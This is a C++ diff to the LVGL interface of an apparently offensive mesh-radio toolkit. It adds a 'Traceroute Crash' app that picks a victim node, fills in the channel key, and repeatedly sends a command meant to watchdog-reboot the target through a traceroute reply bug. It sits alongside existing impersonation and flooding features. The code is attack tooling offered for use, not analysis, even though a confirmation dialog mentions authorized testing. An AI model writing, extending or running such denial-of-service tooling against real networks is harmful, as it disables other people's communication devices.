@@ -36,6 +36,7 @@
 #include "sdcap.h"
 #include "relay.h"
 #include "node_blast/node_blast.h"
+#include "trkill/trkill.h"
 #include "chat/chat.h"
 
 // Merged font (src/hm_font.c): Montserrat ASCII + LVGL FontAwesome symbols +
@@ -99,6 +100,8 @@ static bool scanPending = false;      // async WiFi.scanNetworks() in flight
 static bool logActive = false;        // log page shown -> log lines are nav targets
 static lv_obj_t *blastStatus = nullptr;  // live Node Blast running/idle label
 static lv_obj_t *blastStartBtn = nullptr, *blastStopBtn = nullptr;
+static lv_obj_t *trkillStatus = nullptr;  // live TR-crash running/idle label
+static lv_obj_t *trkillStartBtn = nullptr, *trkillStopBtn = nullptr;
 static lv_obj_t *chatLog = nullptr;      // chat page message container (polled in screenService)
 static uint32_t s_chatSeqSeen = 0;       // last chat message seq rendered into chatLog
 static lv_obj_t *s_volLbl = nullptr, *s_brightLbl = nullptr;  // System sliders' readouts
@@ -509,6 +512,7 @@ static void killPage() {
   scanPending = false;
   logActive = false;
   blastStatus = blastStartBtn = blastStopBtn = nullptr;
+  trkillStatus = trkillStartBtn = trkillStopBtn = nullptr;
   timeLbl = nullptr;
   dfRssiLbl = dfBar = dfChart = nullptr;
   dfSeries = nullptr;
@@ -700,6 +704,8 @@ static lv_obj_t *taBlNames, *taBlShort, *taBlInt, *taBlCount, *taBlChan, *taBlKe
 static lv_obj_t *swBlWantResp;  // "want response" toggle — provoke NodeInfo replies
 static lv_obj_t *ddImpNode, *ddImpChan, *taImpChan, *taImpKey, *taImpText;
 static uint32_t s_impFrom = 0;  // node num picked in the Impersonate page
+static lv_obj_t *ddTkNode, *ddTkChan, *taTkChan, *taTkKey, *taTkInt, *taTkCount;
+static uint32_t s_tkTarget = 0;  // victim node num picked in the TR-crash page
 static lv_obj_t *taIdId, *taIdLong, *taIdShort;  // Identity page fields
 static lv_obj_t *ddChatChan, *taChatChan, *taChatKey, *taChatPort, *taChatText;
 
@@ -1146,6 +1152,87 @@ static void openImpersonate(lv_event_t *) {
   addBtn(page, LV_SYMBOL_PLAY " Send", impSendCb);
   addBack(page, appsBackCb);
   lv_group_focus_obj(taImpText);
+}
+
+// ---- Traceroute Crash (trkill): DoS a node via the traceroute reply bug -----
+static void tkNodePickCb(lv_event_t *) {
+  uint32_t num = 0;
+  if (nodeDbAt(lv_dropdown_get_selected(ddTkNode), &num, nullptr, 0, nullptr)) s_tkTarget = num;
+}
+static void tkChanPickCb(lv_event_t *) {
+  int sel = lv_dropdown_get_selected(ddTkChan);  // 0 = (custom) -> leave fields
+  if (sel <= 0 || sel - 1 >= (int)g_chans.channels_count) return;
+  const hackmesh_Channel &c = g_chans.channels[sel - 1];
+  char h[8];
+  snprintf(h, sizeof(h), "0x%02X", (unsigned)c.hash);
+  lv_textarea_set_text(taTkChan, h);
+  char b64[48] = "";
+  for (int i = 0; i < (int)g_keys.keys_count; i++)
+    if (g_keys.keys[i].id == c.key_id) { b64encode(g_keys.keys[i].psk.bytes, g_keys.keys[i].psk.size, b64, sizeof(b64)); break; }
+  lv_textarea_set_text(taTkKey, b64);
+}
+static void cmdTraceCrash(bool stop) {
+  hackmesh_TraceCrash tc = hackmesh_TraceCrash_init_zero;
+  if (stop) {
+    tc.stop = true;
+  } else {
+    tc.target = s_tkTarget;
+    tc.channel = (uint8_t)strtoul(lv_textarea_get_text(taTkChan), nullptr, 16);
+    tc.key.size = b64decode(lv_textarea_get_text(taTkKey), tc.key.bytes, sizeof(tc.key.bytes));
+    tc.interval_ms = atoi(lv_textarea_get_text(taTkInt));
+    tc.count = atoi(lv_textarea_get_text(taTkCount));
+  }
+  postCmd(CMD_TRACECRASH, hackmesh_TraceCrash_fields, tc);
+}
+static void trkillStopCb(lv_event_t *) { cmdTraceCrash(true); }
+static void trkillStartConfirmed(lv_event_t *) { cmdTraceCrash(false); }
+// Crashes/reboots a real node — gate it hard.
+static void trkillStartCb(lv_event_t *) {
+  if (!s_tkTarget) return;  // no victim picked
+  confirmModal(LV_SYMBOL_WARNING " Crash this node?\nWatchdog-reboots the target (esp. ESP32-C6) for as long as it runs. Only on a mesh you are authorized to test.",
+               trkillStartConfirmed);
+}
+static void openTrkill(lv_event_t *) {
+  s_appsFocus = 7;
+  page = newPage();
+  channelsGet(&g_chans);
+  keysGet(&g_keys);
+  trkillStatus = lv_label_create(page);  // live running/idle indicator (screenService)
+  lv_label_set_text(trkillStatus, "");
+  fieldLabel(page, "target node to crash (from Node DB)");
+  ddTkNode = lv_dropdown_create(page);
+  { String o;
+    int n = nodeDbCount();
+    if (n > 100) n = 100;
+    for (int i = 0; i < n; i++) {
+      char nm[48];
+      uint32_t num;
+      nodeDbAt(i, &num, nm, sizeof(nm), nullptr);
+      if (i) o += "\n";
+      o += nm;
+    }
+    if (!n) o = "(no nodes heard yet)";
+    lv_dropdown_set_options(ddTkNode, o.c_str()); }
+  fullWidth(ddTkNode);
+  lv_obj_add_event_cb(ddTkNode, tkNodePickCb, LV_EVENT_VALUE_CHANGED, NULL);
+  focusable(ddTkNode);
+  tkNodePickCb(nullptr);  // seed s_tkTarget with the first listed node
+  taTkInt = numField(page, "interval ms", "500");
+  taTkCount = numField(page, "count (0=continuous)", "0");
+  fieldLabel(page, "channel (prefills hash + key)");
+  ddTkChan = lv_dropdown_create(page);
+  { String o = "(custom)";
+    for (int i = 0; i < (int)g_chans.channels_count; i++) { o += "\n"; o += g_chans.channels[i].name[0] ? g_chans.channels[i].name : "(unnamed)"; }
+    lv_dropdown_set_options(ddTkChan, o.c_str()); }
+  fullWidth(ddTkChan);
+  lv_obj_add_event_cb(ddTkChan, tkChanPickCb, LV_EVENT_VALUE_CHANGED, NULL);
+  focusable(ddTkChan);
+  taTkChan = txtField(page, "channel hash (hex)", "0x08");
+  taTkKey = txtField(page, "key base64 (AQ==)", "AQ==");
+  trkillStartBtn = addBtn(page, LV_SYMBOL_PLAY " Start crash", trkillStartCb);
+  trkillStopBtn = addBtn(page, LV_SYMBOL_STOP " Stop", trkillStopCb);
+  addBack(page, appsBackCb);
+  lv_group_focus_obj(ddTkNode);
 }
 
 // ---- Identity (our OWN node) ------------------------------------------------
@@ -1789,6 +1876,7 @@ static void openApps(lv_event_t *) {
   listItem(page, LV_SYMBOL_REFRESH, "Relay", openRelay);
   listItem(page, LV_SYMBOL_EYE_OPEN, "Impersonate", openImpersonate);
   listItem(page, LV_SYMBOL_ENVELOPE, "Chat", openChat);
+  listItem(page, LV_SYMBOL_WARNING, "Traceroute Crash", openTrkill);
   listBack(page, onBack);
   focusIdx(s_appsFocus);
 }
@@ -2618,6 +2706,17 @@ void screenService() {
     if (blastStartBtn && blastStopBtn) {
       if (r) { lv_obj_add_flag(blastStartBtn, LV_OBJ_FLAG_HIDDEN); lv_obj_clear_flag(blastStopBtn, LV_OBJ_FLAG_HIDDEN); }
       else   { lv_obj_clear_flag(blastStartBtn, LV_OBJ_FLAG_HIDDEN); lv_obj_add_flag(blastStopBtn, LV_OBJ_FLAG_HIDDEN); }
+    }
+  }
+  static uint32_t lastTrk = 0;
+  if (trkillStatus && now - lastTrk >= 400) {  // live TR-crash indicator
+    lastTrk = now;
+    bool r = traceCrashRunning();
+    lv_label_set_text(trkillStatus, r ? LV_SYMBOL_PLAY " CRASHING" : LV_SYMBOL_STOP " idle");
+    lv_obj_set_style_text_color(trkillStatus, lv_color_hex(r ? 0xff5555 : 0x888888), 0);
+    if (trkillStartBtn && trkillStopBtn) {
+      if (r) { lv_obj_add_flag(trkillStartBtn, LV_OBJ_FLAG_HIDDEN); lv_obj_clear_flag(trkillStopBtn, LV_OBJ_FLAG_HIDDEN); }
+      else   { lv_obj_clear_flag(trkillStartBtn, LV_OBJ_FLAG_HIDDEN); lv_obj_add_flag(trkillStopBtn, LV_OBJ_FLAG_HIDDEN); }
     }
   }
   // Node DB paging: tear the old page down SYNCHRONOUSLY here (we're in the UI
